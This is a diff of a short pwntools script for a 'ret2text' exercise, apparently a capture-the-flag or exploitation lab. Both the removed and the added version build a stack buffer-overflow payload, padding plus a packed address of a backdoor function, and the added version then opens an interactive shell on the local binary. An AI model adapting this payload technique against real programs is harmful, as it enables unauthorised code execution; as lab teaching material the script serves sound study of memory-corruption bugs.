@@ -1,11 +1,7 @@
-#!/usr/bin/env python3
-"""ret2text: overwrite the return address with the existing backdoor()."""
+##!/usr/bin/env python
+from pwn import *
 
-from pwn import p32
-from common import prove, start
-
-e, p = start("ret2text")
-p.recvuntil(b"input:")
-payload = b"A" * 76 + p32(e.symbols["backdoor"])
-p.sendline(payload)
-prove(p)
+sh = process('./ret2text')
+target = 0x804863a
+sh.sendline(b'A' * (0x6c + 4) + p32(target))
+sh.interactive()
